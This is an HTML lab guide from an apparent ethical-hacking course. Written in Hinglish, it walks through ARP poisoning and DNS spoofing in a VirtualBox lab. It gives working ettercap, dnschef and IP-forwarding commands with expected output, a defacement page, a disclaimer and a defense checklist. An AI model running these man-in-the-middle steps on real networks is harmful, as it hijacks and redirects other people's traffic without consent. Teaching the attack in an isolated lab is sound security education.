@@ -1,0 +1,917 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DNS Spoofing Lab Guide — CyberTechAjju</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&family=Rajdhani:wght@400;600;700&display=swap');
+
+  :root {
+    --bg: #0a0a0f;
+    --bg2: #0f0f1a;
+    --card: #12121f;
+    --border: #1e1e3a;
+    --green: #00ff88;
+    --cyan: #00d4ff;
+    --red: #ff3366;
+    --yellow: #ffcc00;
+    --purple: #7c3aed;
+    --text: #c8d6e5;
+    --dim: #5a6a7a;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 16px;
+    line-height: 1.7;
+    overflow-x: hidden;
+  }
+
+  /* Scanline effect */
+  body::before {
+    content: '';
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,136,0.015) 2px,
+      rgba(0,255,136,0.015) 4px
+    );
+    pointer-events: none;
+    z-index: 999;
+  }
+
+  /* Header */
+  .header {
+    background: var(--bg2);
+    border-bottom: 2px solid var(--green);
+    padding: 40px 60px;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .header::after {
+    content: '';
+    position: absolute;
+    bottom: 0; left: 0;
+    width: 100%; height: 2px;
+    background: linear-gradient(90deg, transparent, var(--green), var(--cyan), transparent);
+    animation: scan 3s linear infinite;
+  }
+
+  @keyframes scan {
+    0% { transform: translateX(-100%); }
+    100% { transform: translateX(100%); }
+  }
+
+  .header-badge {
+    display: inline-block;
+    background: var(--green);
+    color: var(--bg);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 11px;
+    padding: 4px 12px;
+    letter-spacing: 3px;
+    margin-bottom: 16px;
+    font-weight: bold;
+  }
+
+  .header h1 {
+    font-family: 'Orbitron', monospace;
+    font-size: 42px;
+    font-weight: 900;
+    color: #fff;
+    line-height: 1.1;
+    margin-bottom: 8px;
+  }
+
+  .header h1 span {
+    color: var(--green);
+    text-shadow: 0 0 20px var(--green);
+  }
+
+  .header-sub {
+    font-family: 'Share Tech Mono', monospace;
+    color: var(--dim);
+    font-size: 13px;
+    letter-spacing: 2px;
+    margin-top: 12px;
+  }
+
+  .header-meta {
+    position: absolute;
+    top: 40px; right: 60px;
+    text-align: right;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 12px;
+    color: var(--dim);
+  }
+
+  .header-meta .author {
+    color: var(--cyan);
+    font-size: 18px;
+    font-weight: bold;
+    margin-bottom: 4px;
+    font-family: 'Orbitron', monospace;
+  }
+
+  /* Container */
+  .container {
+    max-width: 1100px;
+    margin: 0 auto;
+    padding: 50px 40px;
+  }
+
+  /* Diagram box */
+  .diagram {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-left: 4px solid var(--cyan);
+    padding: 30px;
+    margin: 30px 0;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 14px;
+    color: var(--cyan);
+    line-height: 1.8;
+    position: relative;
+  }
+
+  .diagram-title {
+    position: absolute;
+    top: -12px; left: 20px;
+    background: var(--bg);
+    padding: 0 10px;
+    color: var(--dim);
+    font-size: 11px;
+    letter-spacing: 2px;
+  }
+
+  /* Steps */
+  .step {
+    margin: 40px 0;
+    position: relative;
+  }
+
+  .step-header {
+    display: flex;
+    align-items: center;
+    gap: 16px;
+    margin-bottom: 20px;
+  }
+
+  .step-num {
+    background: var(--green);
+    color: var(--bg);
+    font-family: 'Orbitron', monospace;
+    font-weight: 900;
+    font-size: 18px;
+    width: 48px;
+    height: 48px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    flex-shrink: 0;
+    clip-path: polygon(10% 0%, 90% 0%, 100% 50%, 90% 100%, 10% 100%, 0% 50%);
+  }
+
+  .step-title {
+    font-family: 'Orbitron', monospace;
+    font-size: 18px;
+    font-weight: 700;
+    color: #fff;
+  }
+
+  .step-title span {
+    color: var(--green);
+  }
+
+  .step-desc {
+    color: var(--text);
+    margin-bottom: 16px;
+    font-size: 16px;
+    padding-left: 64px;
+  }
+
+  /* Code blocks */
+  .code-block {
+    background: #080810;
+    border: 1px solid var(--border);
+    border-top: 2px solid var(--purple);
+    padding: 0;
+    margin: 12px 0 12px 64px;
+    overflow: hidden;
+    position: relative;
+  }
+
+  .code-label {
+    background: var(--purple);
+    color: #fff;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 10px;
+    padding: 4px 12px;
+    letter-spacing: 2px;
+    display: inline-block;
+  }
+
+  .code-label.windows { background: #0078d4; }
+  .code-label.kali { background: #2d7a2d; }
+  .code-label.file { background: #8b4513; }
+
+  pre {
+    padding: 20px 24px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 13px;
+    color: var(--green);
+    overflow-x: auto;
+    line-height: 1.8;
+  }
+
+  pre .comment { color: var(--dim); }
+  pre .cmd { color: var(--cyan); }
+  pre .highlight { color: var(--yellow); }
+  pre .success { color: var(--green); }
+  pre .error { color: var(--red); }
+
+  /* Info boxes */
+  .info-box {
+    display: flex;
+    gap: 16px;
+    padding: 20px 20px 20px 20px;
+    margin: 12px 0 12px 64px;
+    border-radius: 2px;
+  }
+
+  .info-box.tip {
+    background: rgba(0,255,136,0.05);
+    border: 1px solid rgba(0,255,136,0.2);
+    border-left: 3px solid var(--green);
+  }
+
+  .info-box.warning {
+    background: rgba(255,204,0,0.05);
+    border: 1px solid rgba(255,204,0,0.2);
+    border-left: 3px solid var(--yellow);
+  }
+
+  .info-box.danger {
+    background: rgba(255,51,102,0.05);
+    border: 1px solid rgba(255,51,102,0.2);
+    border-left: 3px solid var(--red);
+  }
+
+  .info-icon {
+    font-size: 20px;
+    flex-shrink: 0;
+    margin-top: 2px;
+  }
+
+  .info-text {
+    font-size: 15px;
+    color: var(--text);
+  }
+
+  .info-text strong {
+    color: #fff;
+    display: block;
+    margin-bottom: 4px;
+    font-family: 'Orbitron', monospace;
+    font-size: 12px;
+    letter-spacing: 1px;
+  }
+
+  /* Divider */
+  .divider {
+    border: none;
+    height: 1px;
+    background: linear-gradient(90deg, transparent, var(--border), transparent);
+    margin: 50px 0;
+  }
+
+  /* Section title */
+  .section-title {
+    font-family: 'Orbitron', monospace;
+    font-size: 13px;
+    letter-spacing: 4px;
+    color: var(--dim);
+    text-transform: uppercase;
+    margin: 50px 0 30px;
+    display: flex;
+    align-items: center;
+    gap: 12px;
+  }
+
+  .section-title::before {
+    content: '//';
+    color: var(--green);
+    font-size: 16px;
+  }
+
+  .section-title::after {
+    content: '';
+    flex: 1;
+    height: 1px;
+    background: var(--border);
+  }
+
+  /* Summary table */
+  .summary-table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 20px 0;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 13px;
+  }
+
+  .summary-table th {
+    background: var(--purple);
+    color: #fff;
+    padding: 12px 16px;
+    text-align: left;
+    letter-spacing: 1px;
+    font-size: 11px;
+  }
+
+  .summary-table td {
+    padding: 12px 16px;
+    border-bottom: 1px solid var(--border);
+    vertical-align: top;
+  }
+
+  .summary-table tr:nth-child(even) td {
+    background: rgba(255,255,255,0.02);
+  }
+
+  .summary-table td:first-child {
+    color: var(--cyan);
+    white-space: nowrap;
+  }
+
+  .summary-table td:last-child {
+    color: var(--green);
+  }
+
+  /* Flow diagram */
+  .flow {
+    display: flex;
+    align-items: center;
+    gap: 0;
+    padding: 30px;
+    background: var(--card);
+    border: 1px solid var(--border);
+    overflow-x: auto;
+    margin: 20px 0;
+  }
+
+  .flow-item {
+    text-align: center;
+    flex-shrink: 0;
+  }
+
+  .flow-box {
+    background: var(--bg2);
+    border: 1px solid var(--purple);
+    padding: 12px 20px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 12px;
+    color: #fff;
+    white-space: nowrap;
+  }
+
+  .flow-box.active {
+    border-color: var(--green);
+    background: rgba(0,255,136,0.05);
+    color: var(--green);
+  }
+
+  .flow-label {
+    font-size: 10px;
+    color: var(--dim);
+    margin-top: 6px;
+    letter-spacing: 1px;
+  }
+
+  .flow-arrow {
+    color: var(--dim);
+    font-size: 20px;
+    padding: 0 8px;
+    flex-shrink: 0;
+  }
+
+  /* Checklist */
+  .checklist {
+    list-style: none;
+    margin: 16px 0 16px 64px;
+  }
+
+  .checklist li {
+    padding: 8px 0;
+    display: flex;
+    align-items: flex-start;
+    gap: 12px;
+    font-size: 15px;
+    border-bottom: 1px solid rgba(255,255,255,0.03);
+  }
+
+  .checklist li::before {
+    content: '✓';
+    color: var(--green);
+    font-family: 'Share Tech Mono', monospace;
+    font-weight: bold;
+    flex-shrink: 0;
+  }
+
+  /* Footer */
+  .footer {
+    background: var(--bg2);
+    border-top: 1px solid var(--border);
+    padding: 40px 60px;
+    text-align: center;
+    font-family: 'Share Tech Mono', monospace;
+  }
+
+  .footer-brand {
+    font-family: 'Orbitron', monospace;
+    font-size: 22px;
+    font-weight: 900;
+    color: var(--green);
+    text-shadow: 0 0 20px var(--green);
+    margin-bottom: 8px;
+  }
+
+  .footer-tag {
+    color: var(--dim);
+    font-size: 12px;
+    letter-spacing: 3px;
+  }
+
+  .disclaimer {
+    background: rgba(255,51,102,0.05);
+    border: 1px solid rgba(255,51,102,0.3);
+    border-left: 4px solid var(--red);
+    padding: 24px 30px;
+    margin: 40px 0;
+  }
+
+  .disclaimer h3 {
+    font-family: 'Orbitron', monospace;
+    color: var(--red);
+    font-size: 14px;
+    letter-spacing: 2px;
+    margin-bottom: 12px;
+  }
+
+  .disclaimer p {
+    font-size: 15px;
+    color: var(--text);
+    line-height: 1.8;
+  }
+
+  @media print {
+    body::before { display: none; }
+    .header::after { display: none; }
+  }
+</style>
+</head>
+<body>
+
+<div class="header">
+  <div class="header-badge">LAB GUIDE v1.0</div>
+  <h1>Active Sniffing &<br><span>DNS Spoofing</span> Attack</h1>
+  <div class="header-sub">// COMPLETE STEP-BY-STEP MANUAL — VIRTUALBOX LAB ENVIRONMENT</div>
+  <div class="header-meta">
+    <div class="author">CyberTechAjju</div>
+    <div>Ethical Hacking Series</div>
+    <div style="margin-top:8px;color:var(--green)">TuteDude</div>
+  </div>
+</div>
+
+<div class="container">
+
+  <!-- DISCLAIMER -->
+  <div class="disclaimer">
+    <h3>⚠️ DISCLAIMER — IMPORTANT</h3>
+    <p>Ye demo sirf <strong>isolated VirtualBox lab environment</strong> ke liye hai — strictly educational purpose. Real networks, public/private WiFi, ya kisi bhi production system pe ye attack karna <strong>illegal hai</strong> aur ITA 2000 ke under criminal offense hai. Sirf apne owned lab mein practice karo.</p>
+  </div>
+
+  <!-- CONCEPT -->
+  <div class="section-title">Attack Concept</div>
+
+  <div class="diagram">
+    <div class="diagram-title">NETWORK TOPOLOGY</div>
+    <pre>
+  ATTACKER (Kali Linux VM)          VICTIM (Windows Host)
+  IP: 10.37.17.192                  IP: 10.37.17.28
+       │                                  │
+       └──────────── WiFi Router ─────────┘
+                    Gateway: 10.37.17.218
+
+  ATTACK FLOW:
+  ┌─────────────────────────────────────────────────────┐
+  │  1. ARP Poison  → Traffic redirect to Kali           │
+  │  2. DNS Spoof   → Domain → Kali IP                   │
+  │  3. Apache      → Fake page serve                    │
+  │  Result: Victim types google.com → HACKED page! 😈   │
+  └─────────────────────────────────────────────────────┘
+    </pre>
+  </div>
+
+  <!-- TOOLS REQUIRED -->
+  <div class="section-title">Tools & Requirements</div>
+
+  <table class="summary-table">
+    <thead>
+      <tr>
+        <th>Component</th>
+        <th>Details</th>
+        <th>Purpose</th>
+      </tr>
+    </thead>
+    <tbody>
+      <tr><td>Kali Linux VM</td><td>VirtualBox — Bridged Adapter</td><td>Attacker Machine</td></tr>
+      <tr><td>Windows Host</td><td>Same WiFi network</td><td>Victim Machine</td></tr>
+      <tr><td>Ettercap</td><td>sudo apt install ettercap-graphical</td><td>ARP Poisoning</td></tr>
+      <tr><td>DNSChef</td><td>Pre-installed in Kali</td><td>DNS Spoofing Server</td></tr>
+      <tr><td>Apache2</td><td>sudo apt install apache2</td><td>Fake Page Server</td></tr>
+    </tbody>
+  </table>
+
+  <hr class="divider">
+
+  <!-- STEPS -->
+  <div class="section-title">Step-by-Step Attack Execution</div>
+
+  <!-- STEP 1 -->
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num">01</div>
+      <div class="step-title">VirtualBox Network <span>Configuration</span></div>
+    </div>
+    <div class="step-desc">
+      Kali VM ko Bridged Adapter pe set karo taaki Windows aur Kali same network pe ho.
+    </div>
+    <div class="code-block">
+      <span class="code-label">VIRTUALBOX SETTINGS</span>
+      <pre><span class="comment"># VirtualBox > Kali VM > Settings > Network</span>
+Adapter 1: <span class="highlight">Bridged Adapter</span>
+Select: [Tera WiFi Adapter Name]
+OK > Start VM</pre>
+    </div>
+  </div>
+
+  <!-- STEP 2 -->
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num">02</div>
+      <div class="step-title">IP Addresses <span>Note Karo</span></div>
+    </div>
+    <div class="step-desc">
+      Dono machines ke IPs note karo — ye poore attack mein use honge.
+    </div>
+    <div class="code-block">
+      <span class="code-label kali">KALI TERMINAL</span>
+      <pre><span class="cmd">ip addr show</span>
+<span class="comment"># eth0 ka inet address note karo</span>
+<span class="success"># Example: 10.37.17.192</span></pre>
+    </div>
+    <div class="code-block">
+      <span class="code-label windows">WINDOWS CMD</span>
+      <pre><span class="cmd">ipconfig</span>
+<span class="comment"># Wi-Fi ka IPv4 Address note karo</span>
+<span class="success"># Example: 10.37.17.28</span>
+<span class="comment"># Default Gateway note karo</span>
+<span class="success"># Example: 10.37.17.218</span></pre>
+    </div>
+    <div class="info-box tip">
+      <div class="info-icon">📋</div>
+      <div class="info-text">
+        <strong>NOTE DOWN KARO</strong>
+        Kali IP, Windows IP, aur Gateway IP — ye teeno values baad mein Ettercap command mein use hongi.
+      </div>
+    </div>
+  </div>
+
+  <!-- STEP 3 -->
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num">03</div>
+      <div class="step-title">Connectivity <span>Test</span></div>
+    </div>
+    <div class="step-desc">
+      Confirm karo dono machines ek dusre ko dekh sakti hain.
+    </div>
+    <div class="code-block">
+      <span class="code-label windows">WINDOWS CMD (Admin)</span>
+      <pre><span class="comment"># Windows Firewall mein ICMP allow karo</span>
+<span class="cmd">netsh advfirewall firewall add rule name="Allow ICMPv4" protocol=icmpv4:8,any dir=in action=allow</span></pre>
+    </div>
+    <div class="code-block">
+      <span class="code-label kali">KALI TERMINAL</span>
+      <pre><span class="cmd">ping 10.37.17.28</span>
+<span class="comment"># Reply aana chahiye</span>
+<span class="success">64 bytes from 10.37.17.28: icmp_seq=1 ttl=128 ✓</span></pre>
+    </div>
+  </div>
+
+  <!-- STEP 4 -->
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num">04</div>
+      <div class="step-title">Apache Setup — <span>Fake Page</span></div>
+    </div>
+    <div class="step-desc">
+      Victim jab spoofed domain pe jaayega toh ye page dikhega.
+    </div>
+    <div class="code-block">
+      <span class="code-label kali">KALI TERMINAL</span>
+      <pre><span class="cmd">sudo apt install apache2 -y</span>
+<span class="cmd">sudo nano /var/www/html/index.html</span></pre>
+    </div>
+    <div class="code-block">
+      <span class="code-label file">PASTE THIS HTML</span>
+      <pre><span class="highlight">&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+&lt;head&gt;&lt;title&gt;Hacked&lt;/title&gt;
+&lt;style&gt;
+body{background:black;margin:0;display:flex;
+justify-content:center;align-items:center;height:100vh;}
+h1{color:#00ff00;font-family:monospace;font-size:60px;
+text-align:center;animation:blink 1s infinite;}
+@keyframes blink{50%{opacity:0;}}
+&lt;/style&gt;&lt;/head&gt;
+&lt;body&gt;
+&lt;h1&gt;⚠️ HACKED&lt;br&gt;by CyberTechAjju 😈&lt;/h1&gt;
+&lt;/body&gt;&lt;/html&gt;</span>
+
+<span class="comment"># CTRL+X > Y > Enter (save)</span></pre>
+    </div>
+    <div class="code-block">
+      <span class="code-label kali">KALI TERMINAL</span>
+      <pre><span class="cmd">sudo service apache2 start</span>
+<span class="comment"># Test: Kali browser mein http://10.37.17.192 kholo</span>
+<span class="success"># Hacked page dikhni chahiye ✓</span></pre>
+    </div>
+  </div>
+
+  <!-- STEP 5 -->
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num">05</div>
+      <div class="step-title">IP Forwarding <span>Enable</span></div>
+    </div>
+    <div class="step-desc">
+      Ye zaroori hai warna victim ka internet band ho jaayega aur attack pakda jaayega.
+    </div>
+    <div class="code-block">
+      <span class="code-label kali">KALI TERMINAL</span>
+      <pre><span class="cmd">echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward</span>
+<span class="success"># Output: 1 ✓</span></pre>
+    </div>
+  </div>
+
+  <!-- STEP 6 -->
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num">06</div>
+      <div class="step-title">DNSChef <span>Start Karo</span></div>
+    </div>
+    <div class="step-desc">
+      DNSChef ek fake DNS server hai — saari DNS queries ko Kali ke IP pe redirect karega.
+    </div>
+    <div class="code-block">
+      <span class="code-label kali">KALI — TERMINAL 1 (New Tab)</span>
+      <pre><span class="cmd">sudo dnschef --fakeip=10.37.17.192 --interface=10.37.17.192</span>
+
+<span class="comment"># Expected output:</span>
+<span class="success">[*] DNSChef started on interface: 10.37.17.192
+[*] Cooking all A replies to point to 10.37.17.192</span></pre>
+    </div>
+    <div class="info-box tip">
+      <div class="info-icon">💡</div>
+      <div class="info-text">
+        <strong>10.37.17.192 REPLACE KARO</strong>
+        Apni actual Kali IP se replace karo. Ye tab tab tak band mat karo jab tak demo khatam na ho.
+      </div>
+    </div>
+  </div>
+
+  <!-- STEP 7 -->
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num">07</div>
+      <div class="step-title">Windows DNS <span>Kali pe Point Karo</span></div>
+    </div>
+    <div class="step-desc">
+      Windows ko bolo ki DNS queries Kali ke paas bhejo.
+    </div>
+    <div class="code-block">
+      <span class="code-label windows">WINDOWS SETTINGS</span>
+      <pre><span class="highlight">Settings > Network & Internet > Wi-Fi
+> Hardware Properties > DNS Server Assignment
+> Edit > Manual > IPv4 ON
+Preferred DNS: 10.37.17.192
+DNS over HTTPS: OFF
+Save</span></pre>
+    </div>
+    <div class="code-block">
+      <span class="code-label windows">WINDOWS CMD (Admin)</span>
+      <pre><span class="cmd">ipconfig /flushdns</span>
+<span class="success">Successfully flushed the DNS Resolver Cache ✓</span></pre>
+    </div>
+  </div>
+
+  <!-- STEP 8 -->
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num">08</div>
+      <div class="step-title">Ettercap — <span>ARP Poisoning</span></div>
+    </div>
+    <div class="step-desc">
+      ARP Poison karke victim ka traffic Kali se guzrne do — MITM position complete.
+    </div>
+    <div class="code-block">
+      <span class="code-label kali">KALI — TERMINAL 2 (New Tab)</span>
+      <pre><span class="cmd">sudo ettercap -T -q -i eth0 -M arp:remote \
+-P dns_spoof \
+/10.37.17.28// /10.37.17.218//</span>
+
+<span class="comment"># Replace with your IPs:
+# /VICTIM_IP// /GATEWAY_IP//</span>
+
+<span class="comment"># Expected output:</span>
+<span class="success">ARP poisoning victims:
+ GROUP 1 : 10.37.17.28 (Victim)
+ GROUP 2 : 10.37.17.218 (Gateway)
+Activating dns_spoof plugin... ✓</span></pre>
+    </div>
+  </div>
+
+  <!-- STEP 9 -->
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num">09</div>
+      <div class="step-title">Firefox <span>DoH Disable</span></div>
+    </div>
+    <div class="step-desc">
+      Firefox ka DNS-over-HTTPS band karo warna custom DNS bypass ho jaayega.
+    </div>
+    <div class="code-block">
+      <span class="code-label windows">FIREFOX SETTINGS</span>
+      <pre><span class="highlight">Firefox > Settings > Privacy & Security
+> Search: "DNS over HTTPS"
+> Enable DNS over HTTPS: OFF</span></pre>
+    </div>
+  </div>
+
+  <!-- STEP 10 -->
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num">10</div>
+      <div class="step-title">🔥 <span>DEMO TIME!</span></div>
+    </div>
+    <div class="step-desc">
+      Ab victim machine pe jaao aur koi bhi HTTP site kholo.
+    </div>
+    <div class="code-block">
+      <span class="code-label windows">WINDOWS FIREFOX</span>
+      <pre><span class="highlight">http://testphp.vulnweb.com
+http://testaspnet.vulnweb.com
+http://testasp.vulnweb.com
+http://neverssl.com</span>
+
+<span class="comment"># Koi bhi ek type karo</span>
+<span class="success">⚠️ HACKED by CyberTechAjju 😈  ← YE DIKHEGA!</span></pre>
+    </div>
+    <div class="info-box warning">
+      <div class="info-icon">⚠️</div>
+      <div class="info-text">
+        <strong>HTTPS SITES KAAM NAHI KARENGI</strong>
+        Google, Facebook HSTS use karte hain — browser automatically HTTPS pe jaata hai. Sirf HTTP sites pe ye attack kaam karta hai. Ye limitation hi students ko HTTPS ki importance samjhati hai!
+      </div>
+    </div>
+  </div>
+
+  <hr class="divider">
+
+  <!-- ATTACK FLOW RECAP -->
+  <div class="section-title">Attack Flow Recap</div>
+
+  <div class="flow">
+    <div class="flow-item">
+      <div class="flow-box active">Victim types<br>testphp.vulnweb.com</div>
+      <div class="flow-label">USER ACTION</div>
+    </div>
+    <div class="flow-arrow">→</div>
+    <div class="flow-item">
+      <div class="flow-box">DNS Query<br>to Kali (DNSChef)</div>
+      <div class="flow-label">DNS SPOOF</div>
+    </div>
+    <div class="flow-arrow">→</div>
+    <div class="flow-item">
+      <div class="flow-box">Returns<br>10.37.17.192</div>
+      <div class="flow-label">FAKE IP</div>
+    </div>
+    <div class="flow-arrow">→</div>
+    <div class="flow-item">
+      <div class="flow-box">HTTP Request<br>to Kali Apache</div>
+      <div class="flow-label">ARP POISON</div>
+    </div>
+    <div class="flow-arrow">→</div>
+    <div class="flow-item">
+      <div class="flow-box active">HACKED PAGE<br>😈</div>
+      <div class="flow-label">RESULT</div>
+    </div>
+  </div>
+
+  <hr class="divider">
+
+  <!-- COMMANDS QUICK REFERENCE -->
+  <div class="section-title">Quick Reference — All Commands</div>
+
+  <table class="summary-table">
+    <thead>
+      <tr>
+        <th>Step</th>
+        <th>Machine</th>
+        <th>Command</th>
+      </tr>
+    </thead>
+    <tbody>
+      <tr>
+        <td>IP Check</td>
+        <td style="color:#2d7a2d">Kali</td>
+        <td><code style="color:var(--cyan)">ip addr show</code></td>
+      </tr>
+      <tr>
+        <td>IP Check</td>
+        <td style="color:#0078d4">Windows</td>
+        <td><code style="color:var(--cyan)">ipconfig</code></td>
+      </tr>
+      <tr>
+        <td>Firewall Fix</td>
+        <td style="color:#0078d4">Windows</td>
+        <td><code style="color:var(--cyan)">netsh advfirewall firewall add rule name="Allow ICMPv4" protocol=icmpv4:8,any dir=in action=allow</code></td>
+      </tr>
+      <tr>
+        <td>Apache Install</td>
+        <td style="color:#2d7a2d">Kali</td>
+        <td><code style="color:var(--cyan)">sudo apt install apache2 -y</code></td>
+      </tr>
+      <tr>
+        <td>Apache Start</td>
+        <td style="color:#2d7a2d">Kali</td>
+        <td><code style="color:var(--cyan)">sudo service apache2 start</code></td>
+      </tr>
+      <tr>
+        <td>IP Forward</td>
+        <td style="color:#2d7a2d">Kali</td>
+        <td><code style="color:var(--cyan)">echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward</code></td>
+      </tr>
+      <tr>
+        <td>DNSChef</td>
+        <td style="color:#2d7a2d">Kali</td>
+        <td><code style="color:var(--cyan)">sudo dnschef --fakeip=KALI_IP --interface=KALI_IP</code></td>
+      </tr>
+      <tr>
+        <td>DNS Flush</td>
+        <td style="color:#0078d4">Windows</td>
+        <td><code style="color:var(--cyan)">ipconfig /flushdns</code></td>
+      </tr>
+      <tr>
+        <td>Ettercap</td>
+        <td style="color:#2d7a2d">Kali</td>
+        <td><code style="color:var(--cyan)">sudo ettercap -T -q -i eth0 -M arp:remote -P dns_spoof /VICTIM_IP// /GATEWAY_IP//</code></td>
+      </tr>
+    </tbody>
+  </table>
+
+  <hr class="divider">
+
+  <!-- DEFENSE -->
+  <div class="section-title">Defense — Session ke liye</div>
+
+  <ul class="checklist">
+    <li><strong>HTTPS Everywhere</strong> — Encryption hoti hai toh DNS spoof ka data kaam nahi karta. HSTS isko aur strong banata hai.</li>
+    <li><strong>DNS over HTTPS (DoH)</strong> — DNS queries encrypt hoti hain, eavesdropping impossible.</li>
+    <li><strong>Dynamic ARP Inspection (DAI)</strong> — Enterprise switches pe ARP poisoning detect aur block karta hai.</li>
+    <li><strong>Static ARP Entries</strong> — Critical systems ke liye manual ARP entries spoof se bachati hain.</li>
+    <li><strong>VPN</strong> — Poora traffic encrypted tunnel se guzarta hai.</li>
+    <li><strong>Network Monitoring</strong> — Wireshark/IDS tools se abnormal ARP traffic detect hota hai.</li>
+  </ul>
+
+</div>
+
+<div class="footer">
+  <div class="footer-brand">CyberTechAjju</div>
+  <div class="footer-tag">KEEP LEARNING KEEP HACKING • ETHICAL HACKING SERIES • TUTEDUDE</div>
+</div>
+
+</body>
+</html>
